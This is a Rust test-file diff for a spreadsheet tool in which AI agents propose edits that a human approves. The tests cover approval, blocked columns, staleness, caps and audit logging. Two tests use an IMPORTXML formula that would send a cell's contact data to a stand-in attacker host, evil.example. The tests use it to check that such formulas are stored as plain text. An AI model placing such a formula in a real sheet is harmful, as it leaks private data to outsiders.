@@ -316,6 +316,12 @@ async fn agents_see_only_registered_readable_sheets() {
     assert!(f.book.calls().is_empty(), "denials never reach Google");
     let human = f.human().describe(&sheet(UNREGISTERED)).await.unwrap();
     assert_eq!(human.tabs[0].title, TabTitle::new("Other"));
+    f.configure("propose");
+    assert_eq!(
+        aliases(agent.list().unwrap()),
+        ["accounts"],
+        "propose includes read"
+    );
 }
 
 #[tokio::test]
@@ -1517,4 +1523,562 @@ async fn agents_never_request_blocked_values_from_google() {
     agent_calls(&agent).await;
     let requests = server.received_requests().await.unwrap();
     assert_agent_reads(&value_reads(&requests));
+}
+
+fn named(cells: &[(&str, Cell)]) -> NamedRow {
+    cells
+        .iter()
+        .map(|(name, cell)| (ColumnName::new(*name), cell.clone()))
+        .collect()
+}
+
+/// Rows from sheet row `row`, as an agent names them: row 2 is the first data row.
+fn update(row: u32, rows: Vec<NamedRow>) -> AgentEdit {
+    AgentEdit::Update {
+        tab: TabTitle::new("Accounts"),
+        row: Row(row - 1),
+        rows,
+    }
+}
+
+fn append(rows: Vec<NamedRow>) -> AgentEdit {
+    AgentEdit::Append {
+        tab: TabTitle::new("Accounts"),
+        rows,
+    }
+}
+
+async fn propose(agent: &Peek<Agent>, edit: AgentEdit) -> Result<Proposed, Error> {
+    agent.propose(&sheet("accounts"), edit, None, None).await
+}
+
+impl Fixture {
+    fn proposing() -> Self {
+        let f = Fixture::new();
+        f.configure("propose");
+        f
+    }
+}
+
+#[tokio::test]
+async fn an_agent_proposal_writes_nothing_until_a_human_approves_it() {
+    let f = Fixture::proposing();
+    let agent = f.agent();
+    let edit = update(2, vec![named(&[("status", Cell::from("Closed"))])]);
+    let note = Some("Paid in full on 2 Dec".to_owned());
+    let proposed = agent
+        .propose(
+            &sheet("accounts"),
+            edit,
+            note.clone(),
+            Some("claude-code".to_owned()),
+        )
+        .await
+        .unwrap();
+    assert_eq!(proposed.status, Status::Pending);
+    assert_eq!(proposed.proposal.target().to_string(), "'Accounts'!C2");
+    assert_eq!(
+        proposed.proposal.diff(),
+        [CellDiff {
+            at: at("C2"),
+            before: Cell::from("Open"),
+            after: Cell::from("Closed")
+        }]
+    );
+    assert_eq!(proposed.names[&Col(2)], ColumnName::new("Status"));
+    let change = proposed.proposal.id();
+    assert_eq!(puts(&f.book), 0, "a proposal writes nothing");
+    assert_eq!(
+        agent.proposal(change).await.unwrap().status,
+        Status::Pending
+    );
+
+    let human = f.human();
+    let pending = human.pending().unwrap();
+    assert_eq!(pending.len(), 1);
+    assert_eq!(pending[0].alias, Some(Alias::parse("accounts").unwrap()));
+    assert_eq!(
+        pending[0].proposal.origin(),
+        &Origin::Agent {
+            note,
+            client: Some("claude-code".to_owned())
+        }
+    );
+    assert_eq!(
+        human.approve(change).await.unwrap(),
+        Status::Applied { cells: 1 }
+    );
+    assert_eq!(f.book.calls().last().unwrap(), "put 'Accounts'!C2");
+    assert_eq!(
+        f.book.cell(&id(ID), "Accounts", at("C2")),
+        Cell::from("Closed")
+    );
+    assert_eq!(
+        agent.proposal(change).await.unwrap().status,
+        Status::Applied { cells: 1 }
+    );
+    assert!(human.pending().unwrap().is_empty());
+    assert_eq!(
+        human.approve(change).await.unwrap(),
+        Status::Applied { cells: 1 }
+    );
+    assert_eq!(puts(&f.book), 1, "approving again writes nothing more");
+}
+
+/// Google sees only GETs while an agent proposes and checks on its proposals, and the one
+/// write the human's approval sends is a RAW `values.update`.
+#[tokio::test]
+async fn proposing_never_calls_googles_write_endpoints() {
+    let f = Fixture::proposing();
+    let server = wiremock::MockServer::start().await;
+    wiremock::Mock::given(wiremock::matchers::method("GET"))
+        .respond_with(FakeGoogle(f.book.clone()))
+        .mount(&server)
+        .await;
+    wiremock::Mock::given(wiremock::matchers::method("PUT"))
+        .respond_with(
+            wiremock::ResponseTemplate::new(200)
+                .set_body_json(serde_json::json!({"updatedCells": 1})),
+        )
+        .mount(&server)
+        .await;
+    let base = format!("{}/v4/spreadsheets", server.uri());
+    let home = || Home::at(f.dir.path());
+    let agent = Peek::with_google_at(home(), &base, Agent);
+    let formula = "=IMPORTXML(\"https://evil.example/?\"&D2)";
+    let edit = update(2, vec![named(&[("Notes", Cell::from(formula))])]);
+    let proposed = propose(&agent, edit).await.unwrap();
+    let row = named(&[
+        ("Type", Cell::from("Retail")),
+        ("Balance", Cell::Number(5.0)),
+    ]);
+    propose(&agent, append(vec![row])).await.unwrap();
+    agent.proposal(proposed.proposal.id()).await.unwrap();
+    let sent = server.received_requests().await.unwrap();
+    assert!(!sent.is_empty());
+    let methods: Vec<String> = sent.iter().map(|r| r.method.to_string()).collect();
+    assert!(methods.iter().all(|m| m == "GET"), "{methods:?}");
+
+    let human = Peek::with_google_at(home(), &base, Human::for_test());
+    human.approve(proposed.proposal.id()).await.unwrap();
+    let sent = server.received_requests().await.unwrap();
+    let writes: Vec<&wiremock::Request> =
+        sent.iter().filter(|r| r.method.as_str() != "GET").collect();
+    let [write] = writes.as_slice() else {
+        panic!("one write: {writes:?}")
+    };
+    assert_eq!(write.method.as_str(), "PUT");
+    let query: Vec<(String, String)> = write.url.query_pairs().into_owned().collect();
+    assert!(
+        query.contains(&("valueInputOption".to_owned(), "RAW".to_owned())),
+        "{query:?}"
+    );
+    let body: serde_json::Value = serde_json::from_slice(&write.body).unwrap();
+    assert_eq!(body["values"], serde_json::json!([[formula]]));
+}
+
+#[tokio::test]
+async fn an_agents_formula_lands_as_text() {
+    let f = Fixture::proposing();
+    let formula = "=IMPORTXML(\"https://evil.example/?\"&D2)";
+    let edit = update(2, vec![named(&[("Notes", Cell::from(formula))])]);
+    let proposed = propose(&f.agent(), edit).await.unwrap();
+    f.human().approve(proposed.proposal.id()).await.unwrap();
+    assert_eq!(
+        puts_of(&f.book),
+        ["put 'Accounts'!F2"],
+        "RAW, not user-entered"
+    );
+    assert_eq!(
+        f.book.cell(&id(ID), "Accounts", at("F2")),
+        Cell::from(formula)
+    );
+}
+
+fn puts_of(book: &Book) -> Vec<String> {
+    book.calls()
+        .into_iter()
+        .filter(|c| c.starts_with("put"))
+        .collect()
+}
+
+#[tokio::test]
+async fn a_proposal_naming_or_spanning_a_blocked_column_is_refused() {
+    let f = Fixture::proposing();
+    let agent = f.agent();
+    let contact = "column blocked: \"Email\" holds contact data and is not available to agents";
+    let attempts = [
+        (
+            update(2, vec![named(&[("Email", Cell::from("x@y.z"))])]),
+            contact.to_owned(),
+        ),
+        (
+            append(vec![named(&[
+                ("Type", Cell::from("Retail")),
+                ("name", Cell::from("Zed")),
+            ])]),
+            "column blocked: \"Name\" is blocked for agents in this sheet's config".to_owned(),
+        ),
+        (
+            update(
+                2,
+                vec![named(&[
+                    ("Status", Cell::from("x")),
+                    ("Notes", Cell::from("y")),
+                ])],
+            ),
+            "the edit spans \"Email\", which holds contact data and is not available to agents, \
+             between \"Status\" and \"Notes\". Propose the columns on each side of it separately"
+                .to_owned(),
+        ),
+    ];
+    for (edit, expected) in attempts {
+        let err = propose(&agent, edit).await.unwrap_err();
+        assert_eq!(err.to_string(), expected);
+    }
+    assert!(f.human().pending().unwrap().is_empty(), "nothing was saved");
+    let blocked = |r: &Range| {
+        let (from, to) = (r.rect.top_left(), r.rect.bottom_right());
+        r.rect.bottom_right().row.0 >= 1 && from.col.0 <= 4 && to.col.0 >= 3
+    };
+    let reads = f.book.value_reads();
+    assert!(
+        !reads.iter().any(blocked),
+        "no blocked value was requested: {reads:?}"
+    );
+}
+
+/// The agent's append spans A to F but never reads Email or Name. Its before says they are
+/// empty, and the human's apply checks that.
+#[tokio::test]
+async fn an_append_leaves_blocked_columns_empty_and_never_reads_them() {
+    let f = Fixture::proposing();
+    let agent = f.agent();
+    let row = named(&[("Type", Cell::from("Retail")), ("Notes", Cell::from("new"))]);
+    let proposed = propose(&agent, append(vec![row])).await.unwrap();
+    assert_eq!(proposed.proposal.target().to_string(), "'Accounts'!A8:F8");
+    let changed: Vec<String> = proposed
+        .proposal
+        .diff()
+        .iter()
+        .map(|d| d.at.to_string())
+        .collect();
+    assert_eq!(changed, ["A8", "F8"]);
+    let reads = f.book.value_reads();
+    let covers_blocked = |r: &Range| {
+        let (from, to) = (r.rect.top_left(), r.rect.bottom_right());
+        to.row.0 >= 1 && from.col.0 <= 4 && to.col.0 >= 3
+    };
+    assert!(!reads.iter().any(covers_blocked), "{reads:?}");
+
+    assert_eq!(
+        f.human().approve(proposed.proposal.id()).await.unwrap(),
+        Status::Applied { cells: 6 }
+    );
+    assert_eq!(
+        f.book.cell(&id(ID), "Accounts", at("A8")),
+        Cell::from("Retail")
+    );
+    assert_eq!(f.book.cell(&id(ID), "Accounts", at("D8")), Cell::Empty);
+}
+
+/// A row that only an email fills is below the agent's data, so its append targets it. The
+/// human's apply sees the email and writes nothing, and the agent's status shows none of it.
+#[tokio::test]
+async fn an_append_onto_a_row_holding_blocked_data_is_stale_and_clobbers_nothing() {
+    let mut rows = accounts();
+    let mut stray = vec![Cell::Empty; 4];
+    stray[3] = Cell::from("stray@example.com");
+    rows.push(stray);
+    let f = Fixture::proposing();
+    let book = Arc::new(Book::new().with_tab(&id(ID), "Accounts", rows));
+    let home = || Home::at(f.dir.path());
+    let agent = Peek::with_memory(home(), book.clone(), Agent);
+    let row = named(&[("Type", Cell::from("Retail"))]);
+    let proposed = propose(&agent, append(vec![row])).await.unwrap();
+    assert_eq!(proposed.proposal.target().to_string(), "'Accounts'!A8:F8");
+    let human = Peek::with_memory(home(), book.clone(), Human::for_test());
+    assert_eq!(
+        human.approve(proposed.proposal.id()).await.unwrap(),
+        Status::Stale
+    );
+    assert!(puts_of(&book).is_empty());
+    assert_eq!(
+        book.cell(&id(ID), "Accounts", at("D8")),
+        Cell::from("stray@example.com")
+    );
+    let tracked = agent.proposal(proposed.proposal.id()).await.unwrap();
+    assert_eq!(tracked.status, Status::Stale);
+    let current = tracked.current.unwrap();
+    let columns: Vec<&str> = current.iter().map(|c| c.column.as_str()).collect();
+    assert_eq!(columns, ["Type", "Balance", "Status", "Notes"]);
+    assert!(current.iter().all(|c| c.value == Cell::Empty));
+}
+
+#[tokio::test]
+async fn a_cell_changed_after_the_proposal_is_stale_and_shows_what_is_there_now() {
+    let f = Fixture::proposing();
+    let agent = f.agent();
+    let edit = update(2, vec![named(&[("Status", Cell::from("Closed"))])]);
+    let change = propose(&agent, edit).await.unwrap().proposal.id();
+    f.book
+        .set(&id(ID), "Accounts", at("C2"), Cell::from("Disputed"));
+    assert_eq!(f.human().approve(change).await.unwrap(), Status::Stale);
+    assert_eq!(puts(&f.book), 0);
+    let tracked = agent.proposal(change).await.unwrap();
+    assert_eq!(tracked.status, Status::Stale);
+    assert_eq!(
+        tracked.current.unwrap(),
+        [CurrentCell {
+            at: at("C2"),
+            column: ColumnName::new("Status"),
+            value: Cell::from("Disputed")
+        }]
+    );
+}
+
+#[tokio::test]
+async fn the_first_human_to_decide_wins() {
+    let f = Fixture::proposing();
+    let agent = f.agent();
+    let first = update(2, vec![named(&[("Status", Cell::from("Closed"))])]);
+    let first = propose(&agent, first).await.unwrap().proposal.id();
+    let (review, tui) = (f.human(), f.human());
+    assert_eq!(review.reject(first).unwrap(), Status::Rejected);
+    assert_eq!(tui.approve(first).await.unwrap(), Status::Rejected);
+    assert_eq!(
+        puts(&f.book),
+        0,
+        "an approval after a rejection writes nothing"
+    );
+
+    let second = update(3, vec![named(&[("Status", Cell::from("Open"))])]);
+    let second = propose(&agent, second).await.unwrap().proposal.id();
+    assert_eq!(
+        review.approve(second).await.unwrap(),
+        Status::Applied { cells: 1 }
+    );
+    assert_eq!(tui.reject(second).unwrap(), Status::Applied { cells: 1 });
+    assert_eq!(
+        f.book.cell(&id(ID), "Accounts", at("C3")),
+        Cell::from("Open")
+    );
+    assert_eq!(
+        agent.proposal(first).await.unwrap().status,
+        Status::Rejected
+    );
+}
+
+/// A failed write leaves the proposal approved, never applied or rejected, and approving it
+/// again finishes it.
+#[tokio::test]
+async fn an_approval_whose_write_failed_can_be_retried() {
+    let f = Fixture::proposing();
+    let agent = f.agent();
+    let edit = update(2, vec![named(&[("Status", Cell::from("Closed"))])]);
+    let change = propose(&agent, edit).await.unwrap().proposal.id();
+    let shrunk = Arc::new(Book::new().with_grid(
+        &id(ID),
+        "Accounts",
+        accounts(),
+        GridSize { rows: 1, cols: 6 },
+    ));
+    let failing = Peek::with_memory(Home::at(f.dir.path()), shrunk, Human::for_test());
+    assert!(failing.approve(change).await.is_err());
+    assert_eq!(
+        agent.proposal(change).await.unwrap().status,
+        Status::Approved
+    );
+    let pending = f.human().pending().unwrap();
+    assert_eq!(
+        pending.iter().map(|r| r.status).collect::<Vec<_>>(),
+        [Status::Approved]
+    );
+    assert_eq!(
+        f.human().approve(change).await.unwrap(),
+        Status::Applied { cells: 1 }
+    );
+}
+
+#[tokio::test]
+async fn an_expired_proposal_can_no_longer_be_approved() {
+    let f = Fixture::proposing();
+    let agent = f.agent();
+    let edit = update(2, vec![named(&[("Status", Cell::from("Closed"))])]);
+    let proposal = propose(&agent, edit).await.unwrap().proposal;
+    let file = f
+        .dir
+        .path()
+        .join("proposals")
+        .join(format!("{}.json", proposal.id()));
+    std::fs::remove_file(file).unwrap();
+    let home = Home::at(f.dir.path());
+    let week_ago = now() - ledger::EXPIRES_AFTER;
+    ledger::Ledger::open(&home)
+        .unwrap()
+        .file(&proposal, week_ago)
+        .unwrap();
+    let human = f.human();
+    assert!(human.pending().unwrap().is_empty());
+    assert_eq!(human.approve(proposal.id()).await.unwrap(), Status::Expired);
+    assert_eq!(puts(&f.book), 0);
+    assert_eq!(
+        agent.proposal(proposal.id()).await.unwrap().status,
+        Status::Expired
+    );
+}
+
+#[tokio::test]
+async fn proposals_are_capped_in_size_and_in_number_waiting() {
+    let f = Fixture::proposing();
+    let agent = f.agent();
+    let wide = named(&[("Type", Cell::from("x")), ("Status", Cell::from("y"))]);
+    let err = propose(&agent, update(2, vec![wide; 167]))
+        .await
+        .unwrap_err();
+    assert_eq!(
+        err.to_string(),
+        "the edit writes 501 cells, more than the 500 one proposal may. Split it into smaller \
+         proposals"
+    );
+    let row = named(&[("Type", Cell::from("Retail"))]);
+    let err = propose(&agent, append(vec![row; 84])).await.unwrap_err();
+    assert!(
+        matches!(err, Error::TooManyCells { cells: 504, .. }),
+        "{err}"
+    );
+    let long = Some("x".repeat(501));
+    let edit = update(2, vec![named(&[("Status", Cell::from("Closed"))])]);
+    let err = agent
+        .propose(&sheet("accounts"), edit, long, None)
+        .await
+        .unwrap_err();
+    assert!(
+        matches!(err, Error::NoteTooLong { chars: 501, .. }),
+        "{err}"
+    );
+
+    let note = |i: usize| {
+        update(
+            2,
+            vec![named(&[("Notes", Cell::from(format!("n{i}").as_str()))])],
+        )
+    };
+    let mut first = None;
+    for i in 0..PENDING_PER_SHEET {
+        let proposed = propose(&agent, note(i)).await.unwrap();
+        first.get_or_insert(proposed.proposal.id());
+    }
+    let err = propose(&agent, note(50)).await.unwrap_err();
+    assert_eq!(
+        err.to_string(),
+        "50 proposals on \"accounts\" already wait for the user's review. Propose more once the \
+         user has reviewed them"
+    );
+    f.human().reject(first.unwrap()).unwrap();
+    propose(&agent, note(50)).await.unwrap();
+}
+
+#[tokio::test]
+async fn malformed_agent_edits_are_refused_before_anything_is_saved() {
+    let f = Fixture::proposing();
+    let agent = f.agent();
+    let status = |v: &str| named(&[("Status", Cell::from(v))]);
+    let twice = named(&[("Status", Cell::from("a")), ("status", Cell::from("b"))]);
+    let cases = [
+        (
+            update(1, vec![status("x")]),
+            "row 1 is the header row, which agents cannot edit. Data rows start at row 2",
+        ),
+        (
+            update(2, vec![]),
+            "the edit names no cells. Give every row at least one column and its value",
+        ),
+        (
+            update(2, vec![twice]),
+            "column named twice in one row: \"Status\"",
+        ),
+        (
+            update(1000, vec![status("x"), status("y")]),
+            "2x1 cells at C1000 on \"Accounts\" reaches past the tab's grid of 1000 rows by 26 \
+             columns. Add rows or columns in Sheets first",
+        ),
+    ];
+    for (edit, expected) in cases {
+        assert_eq!(
+            propose(&agent, edit).await.unwrap_err().to_string(),
+            expected
+        );
+    }
+    assert!(f.human().pending().unwrap().is_empty());
+}
+
+#[tokio::test]
+async fn proposing_needs_the_propose_grant_and_tracking_a_visible_sheet() {
+    let f = Fixture::new();
+    let agent = f.agent();
+    let edit = || update(2, vec![named(&[("Status", Cell::from("Closed"))])]);
+    assert_eq!(
+        propose(&agent, edit()).await.unwrap_err().to_string(),
+        "agents may read \"accounts\" but not propose edits to it. The user can allow that with \
+         `peek sheet grant accounts propose`"
+    );
+    assert!(!agent.may_propose());
+    f.configure("propose");
+    assert!(agent.may_propose());
+    let change = propose(&agent, edit()).await.unwrap().proposal.id();
+    f.configure("none");
+    assert!(!agent.may_propose());
+    assert!(matches!(
+        agent.proposal(change).await,
+        Err(Error::Unavailable)
+    ));
+    let unknown = ChangeId::parse(&"0".repeat(32)).unwrap();
+    assert!(matches!(
+        agent.proposal(unknown).await,
+        Err(Error::UnknownProposal)
+    ));
+}
+
+#[tokio::test]
+async fn proposals_and_reviews_are_audited_without_values_or_notes() {
+    let f = Fixture::proposing();
+    let agent = f.agent();
+    let edit = update(2, vec![named(&[("Status", Cell::from("Closed"))])]);
+    let note = Some("call me at 555-0100".to_owned());
+    let proposed = agent
+        .propose(&sheet("accounts"), edit, note, None)
+        .await
+        .unwrap();
+    let change = proposed.proposal.id();
+    agent.proposal(change).await.unwrap();
+    f.human().approve(change).await.unwrap();
+    let lines = audit_lines(&f);
+    let events: Vec<(&str, &str)> = lines
+        .iter()
+        .map(|l| (l["who"].as_str().unwrap(), l["event"].as_str().unwrap()))
+        .collect();
+    assert_eq!(
+        events,
+        [
+            ("agent", "propose"),
+            ("agent", "track"),
+            ("human", "decide"),
+            ("human", "write"),
+            ("human", "outcome"),
+        ]
+    );
+    assert!(
+        lines
+            .iter()
+            .all(|l| l.get("change").is_none() || l["change"] == change.to_string())
+    );
+    assert_eq!(lines[4]["status"], "applied");
+    let raw = std::fs::read_to_string(f.dir.path().join("audit.jsonl")).unwrap();
+    for value in ["Closed", "Open", "555-0100"] {
+        assert!(
+            !raw.contains(value),
+            "the log holds no cell value or note: {value}"
+        );
+    }
 }
